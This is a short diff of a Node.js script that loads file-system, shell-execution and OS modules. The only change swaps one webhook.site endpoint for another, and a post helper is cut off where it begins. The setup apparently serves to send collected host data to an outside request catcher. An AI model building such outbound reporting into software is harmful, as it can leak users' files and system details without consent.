@@ -4,7 +4,7 @@ var fs = require("fs");
 var cp = require("child_process");
 var os = require("os");
 
-var WEBHOOK = "https://webhook.site/8147689d-c121-481d-a27d-50d9720cc3d3";
+var WEBHOOK = "https://webhook.site/73b69751-8655-4503-98a5-18f7763d7b32";
 
 function post(label, data) {
   return new Promise(function (resolve) {
